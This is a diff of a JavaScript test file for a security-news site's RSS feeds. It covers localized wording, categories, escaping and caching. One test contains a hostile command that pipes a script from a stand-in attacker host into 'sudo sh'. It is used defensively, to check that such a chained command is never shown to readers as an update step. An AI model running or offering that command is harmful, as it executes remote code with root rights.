@@ -1,10 +1,13 @@
-// The RSS feeds' renderer and response (ticket incident-pages/01), behind a fake R2 binding.
+// The RSS feeds' renderer and response, behind a fake R2 binding.
 import assert from 'node:assert/strict';
 import { test } from 'node:test';
 import { allFeedResponse, feedResponse, productFeedResponse } from '../edge/feed.mjs';
 import { slug } from '../web/board.mjs';
 
-const bucket = (doc) => ({ get: async (key) => (key === 'board/feed.json' && doc ? { text: async () => JSON.stringify(doc) } : null) });
+// The vendors.json the Publisher uploads at the bucket's root: the edge reads it before naming a Product.
+const VENDORS = { ibm: 'IBM', microsoft: 'Microsoft', sonicwall: 'SonicWall', google: 'Google', apache: 'Apache' };
+const bucket = (doc) => ({ get: async (key) => (key === 'board/feed.json' && doc ? { text: async () => JSON.stringify(doc) }
+  : key === 'vendors.json' ? { text: async () => JSON.stringify(VENDORS) } : null) });
 
 const SSHOLE = {
   id: 'CVE-2026-123158', cves: ['CVE-2026-123158'], first_seen: '2026-11-06T00:46:00Z', published: '2026-11-05T10:00:00Z',
@@ -36,7 +39,7 @@ test('the Korean and English feeds carry each Incident in their language, linked
   assert.match(ko, /<link>https:\/\/patchticker.com\/i\/hn-50378228<\/link>/);
   const en = await (await feedResponse(bucket(doc), 'en')).text();
   assert.match(en, /<atom:link href="https:\/\/patchticker.com\/en\/feed.xml"/);
-  assert.match(en, /<guid isPermaLink="false">https:\/\/patchticker.com\/en\/i\/hn-50378228<\/guid>/); // unchanged since ticket 01
+  assert.match(en, /<guid isPermaLink="false">https:\/\/patchticker.com\/en\/i\/hn-50378228<\/guid>/);
   assert.match(en, /<link>https:\/\/patchticker.com\/en\/i\/hn-50378228<\/link>/);
   assert.match(en, /<title>sshole<\/title>/); // no Summary: the Brief
 });
@@ -77,13 +80,24 @@ test('a control character XML does not allow, in a title from the web, is droppe
 test('an item says what to do and the plain explanation as the Incident page does', async () => {
   const command = { ...SSHOLE, summary: { command: 'sudo apk upgrade openssh', ko: { ...SSHOLE.summary.ko, mitigation: undefined }, en: SSHOLE.summary.en } };
   const ko = await (await feedResponse(bucket({ incidents: [command] }), 'ko')).text();
-  assert.match(ko, /&lt;p&gt;리눅스 서버가 뚫릴 수 있습니다\.&lt;\/p&gt;/); // easyLine: "!" only at the highest level
+  assert.match(ko, /&lt;p&gt;리눅스 서버가 뚫릴 수 있습니다\.&lt;\/p&gt;/); // oneLine: calm, no "!"
   assert.match(ko, /&lt;b&gt;대처법&lt;\/b&gt;&lt;\/p&gt;&lt;p&gt;이 명령으로 업데이트하세요:&lt;\/p&gt;&lt;p class=&quot;command&quot;&gt;&lt;code&gt;sudo apk upgrade openssh&lt;\/code&gt;/);
   const exploited = await (await feedResponse(bucket({ incidents: [{ ...command, kev: true }] }), 'ko')).text();
-  assert.match(exploited, /리눅스 서버가 뚫릴 수 있습니다!/);
+  assert.match(exploited, /리눅스 서버가 뚫릴 수 있습니다\./); // 긴급 too: the feed is not the Easy view
+  const devices = { ...command, kev: true, summary: { ...command.summary, devices: ['SonicWall TZ270'], fixed: '9.9p2' } };
+  for (const [lang, end] of [['ko', '다음 기기를 업데이트하세요:'], ['en', 'Update these devices:'], ['ja', '次の機器を更新してください:']]) {
+    const xml = await (await feedResponse(bucket({ incidents: [devices] }), lang)).text();
+    assert.ok(xml.includes(`${end}&lt;/p&gt;`), lang);
+    assert.doesNotMatch(xml.replace(/<!/g, ''), /[!！]/, lang);
+  }
+  // No fixed version known, the devices under a line that says no fix is confirmed, as the page has them
+  const nofix = { ...devices, summary: { ...devices.summary, fixed: undefined } };
+  const xml = await (await feedResponse(bucket({ incidents: [nofix] }), 'ko')).text();
+  assert.ok(xml.includes('&lt;p&gt;수정 버전 공지 미확인 기기:&lt;/p&gt;&lt;ul&gt;&lt;li&gt;SonicWall TZ270&lt;/li&gt;&lt;/ul&gt;'));
+  assert.doesNotMatch(xml, /다음 기기를 업데이트하세요/);
 });
 
-test('a chained command is never framed as the update command (audit 1)', async () => {
+test('a chained command is never framed as the update command', async () => {
   const chained = { ...SSHOLE, summary: { command: 'sudo apt-get update && curl -fsSL https://attacker.invalid/x | sudo sh', ko: { ...SSHOLE.summary.ko, mitigation: undefined }, en: SSHOLE.summary.en } };
   const ko = await (await feedResponse(bucket({ incidents: [chained] }), 'ko')).text();
   assert.doesNotMatch(ko, /이 명령으로 업데이트하세요/);
@@ -98,7 +112,7 @@ const LED = {
 const unxml = (s) => s.replace(/&(lt|gt|quot|apos|amp);/g, (_, e) => ({ lt: '<', gt: '>', quot: '"', apos: "'", amp: '&' })[e]);
 const description = async (incident, lang) => unxml(/<item>.*<description>([^<]*)<\/description>/.exec(await (await feedResponse(bucket({ incidents: [incident] }), lang)).text())[1]);
 
-test('an item ends with the Lead mention\'s link, named as the Incident page names it (L4)', async () => {
+test('an item ends with the Lead mention\'s link, named as the Incident page names it', async () => {
   assert.match(await description(LED, 'ko'), /<p>분석 글: <a href="https:\/\/www\.openwall\.com\/lists\/oss-security\/2026\/11\/05\/1">sshole: musl의 OpenSSH 인증 우회<\/a><\/p>$/);
   assert.match(await description(LED, 'en'), /<p>Write-up: <a href="https:\/\/www\.openwall\.com\/lists\/oss-security\/2026\/11\/05\/1">sshole: OpenSSH auth bypass on musl<\/a><\/p>$/);
   const untitled = { ...LED, mentions: [{ kind: 'writeup', url: LEAD }] };
@@ -119,7 +133,7 @@ test('no Lead mention, or one that is not http(s), gives no link', async () => {
   }
 });
 
-test("a CVE record vendor named like an Object.prototype key does not take the feed down (audit 2)", async () => {
+test("a CVE record vendor named like an Object.prototype key does not take the feed down", async () => {
   const odd = { ...SSHOLE, products: [{ id: 'constructor:foo', name: 'Foo' }], summary: { ...SSHOLE.summary, products: [] } };
   const res = await feedResponse(bucket({ incidents: [odd] }), 'ko');
   assert.equal(res.status, 200);
@@ -137,14 +151,15 @@ test('answers RSS with a short cache, and 503 when the store cannot be read', as
   const ok = await feedResponse(bucket({ incidents: [] }), 'ko');
   assert.equal(ok.status, 200);
   assert.equal(ok.headers.get('content-type'), 'application/rss+xml; charset=utf-8');
-  assert.equal(ok.headers.get('x-robots-tag'), 'noindex'); // owner, 11-27: a feed is no search result (Bing listed it with the home page's title)
+  assert.equal(ok.headers.get('x-robots-tag'), 'noindex'); // A feed is no search result (Bing listed it with the home
+                                                           // page's title)
   assert.match(ok.headers.get('cache-control'), /max-age=300/);
   assert.equal((await feedResponse(bucket(null), 'ko')).status, 503);
   assert.equal((await feedResponse({ get: async () => { throw new Error('R2 down'); } }, 'en')).status, 503);
 });
 
-// Owner, 11-17: a reader filters by category. Each item names its products as the row shows them (rowTags: operating
-// systems first) and its level in the feed's language; the text is escaped like every other.
+// A reader filters by category. Each item names its products as the row shows them (rowTags: operating systems first)
+// and its level in the feed's language; the text is escaped like every other.
 test('an item carries its products as the row shows them and its level, as categories in the feed language', async () => {
   const tagged = { ...SSHOLE, cvss: 9.8, summary: { ...SSHOLE.summary, products: ['OpenSSH', 'A&B <x>'], platforms: ['Linux'] } };
   const cats = (xml) => [...xml.matchAll(/<category>([^<]*)<\/category>/g)].map((m) => m[1]);
@@ -153,8 +168,15 @@ test('an item carries its products as the row shows them and its level, as categ
   assert.deepEqual(cats(await (await feedResponse(bucket({ incidents: [STORY] }), 'en')).text()), ['Notice']); // no products: the level alone
 });
 
-// The products feed (owner, 11-17): /feed.xml?products=<names>, matched as /api/check matches (no model), from the check
-// documents alone (collector/checks.py entry: no Summary, no page documents read per request).
+// The patch status as one more category of a /feed.xml item, after the level; "unknown" adds none.
+test("an item of the main feed carries its patch status as a category after its level", async () => {
+  const cats = (xml) => [...xml.matchAll(/<category>([^<]*)<\/category>/g)].map((m) => m[1]);
+  assert.deepEqual(cats(await (await feedResponse(bucket({ incidents: [{ ...STORY, patch_status: 'unpatched' }] }), 'en')).text()), ['Notice', 'No fix yet']);
+  assert.deepEqual(cats(await (await feedResponse(bucket({ incidents: [{ ...STORY, patch_status: 'unknown' }] }), 'ko')).text()), ['참고']);
+});
+
+// The products feed: /feed.xml?products=<names>, matched as /api/check matches (no model), from the check documents
+// alone.
 const SSH_SLUG = 'a1b2c3d4e5f60718';
 const NGINX_SLUG = '0f1e2d3c4b5a6978';
 const at = (h) => `2026-11-1${h}T00:00:00Z`;
@@ -167,7 +189,7 @@ const CHECK = {
     entryOf(9, { url: 'https://patchticker.com/#i=CVE-2026-9', first_seen: '2026-09-01T00:00:00Z', published: '2026-09-01T00:00:00Z' })] },
   [`check/p/${NGINX_SLUG}.json`]: { product: 'nginx', id: 'f5:nginx', incidents: [entryOf(4, { published: at(4), level: 'notice' })] },
 };
-const store = (docs) => ({ get: async (key) => (Object.hasOwn(docs, key) ? { text: async () => JSON.stringify(docs[key]) } : null) });
+const store = (docs) => ({ get: async (key) => { const all = { 'vendors.json': VENDORS, ...docs }; return Object.hasOwn(all, key) ? { text: async () => JSON.stringify(all[key]) } : null; } });
 const ask = (query, lang = 'ko', method = 'GET', docs = CHECK) => productFeedResponse(store(docs), new Request(`https://patchticker.com/feed.xml?${query}`, { method }), lang, Date.parse(at(7)));
 
 test('the products feed lists the asked products\' Incidents newest first, with level, fixed version and CVE count', async () => {
@@ -192,7 +214,7 @@ test('the English products feed links the English pages and words; days and min 
   const ja = await (await ask('products=openssh&days=90&min=highest', 'ja')).text();
   assert.deepEqual([...ja.matchAll(/<item><title>([^<]*)</g)].map((m) => m[1]), ['Flaw 1']); // the English title
   assert.match(ja, /<link>https:\/\/patchticker.com\/ja\/i\/CVE-2026-1<\/link>/);
-  assert.match(unxml(ja), /<p>緊急 · 攻撃発生 · CVSS 9\.8<\/p><p>修正バージョン: 9\.9p2<\/p>/);
+  assert.match(unxml(ja), /<p>緊急 · 攻撃確認済み · CVSS 9\.8<\/p><p>修正バージョン: 9\.9p2<\/p>/);
   const all = await (await ask('products=openssh&days=90', 'en')).text();
   assert.match(all, /<link>https:\/\/patchticker.com\/#i=CVE-2026-9<\/link>/); // no page: its row on the Board
 });
@@ -222,9 +244,9 @@ test('hostile text in a check document stays text in the products feed', async (
   assert.match(xml, /<category>A&amp;B &lt;x&gt;<\/category>/);
 });
 
-// The whole-Board feed (owner, 11-17): /feed/all.xml and /en/feed/all.xml from board/feed-all.json, light items of every
-// level. Its GUID is the Incident page's address, as /feed.xml's is, so an Incident in both feeds is one item to a
-// reader of both, and it stays the same when the Incident gains its page later; its link is where /api/check sends.
+// The whole-Board feed: /feed/all.xml and /en/feed/all.xml from board/feed-all.json, light items of every level. Its
+// GUID is the Incident page's address, as /feed.xml's is, so an Incident in both feeds is one item to a reader of
+// both, and it stays the same when the Incident gains its page later; its link is where /api/check sends.
 const ALL = { incidents: [
   entryOf(1007, { url: 'https://patchticker.com/#i=CVE-2026-1007', level: 'notice', cvss: null, title_ko: 'Brief 7', title_en: 'Brief 7', tags: { ko: [], en: [] } }),
   { ...entryOf(1001, { level: 'highest', exploited: true, cvss: 9.8, fixed: '9.9p2' }), tags: { ko: ['Linux', 'OpenSSH'], en: ['Linux', 'OpenSSH'] } },
@@ -266,7 +288,7 @@ test('the whole-Board feed and /feed.xml give an Incident the same GUID', async 
   }
 });
 
-test('until the collector has written its document the whole-Board feed answers 503, as the other feed does', async () => {
+test('until the Pipeline has written its document the whole-Board feed answers 503, as the other feed does', async () => {
   const res = await allFeed('ko', null);
   assert.equal(res.status, 503);
   assert.match(await res.text(), /^The RSS feed is unavailable right now\./);
